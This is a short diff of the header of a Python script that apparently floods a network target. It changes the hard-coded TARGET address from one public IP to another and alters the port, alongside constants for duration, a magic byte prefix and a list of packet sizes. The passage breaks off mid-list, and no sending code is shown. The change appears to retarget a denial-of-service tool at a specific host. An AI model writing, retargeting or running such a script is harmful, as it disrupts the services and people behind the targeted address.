@@ -1,8 +1,8 @@
 import socket, os, struct, random, time
 from multiprocessing import Process, Value, ctypes
 
-TARGET   = "34.0.15.204"
-PORT     = 28992
+TARGET   = "34.0.15.248"
+PORT     = 13162
 DURATION = 340
 MAGIC    = bytes.fromhex("452ab70f")
 SIZES    = [9,10,12,14,16,20,22,23,24,27,28,29,30,31,32,
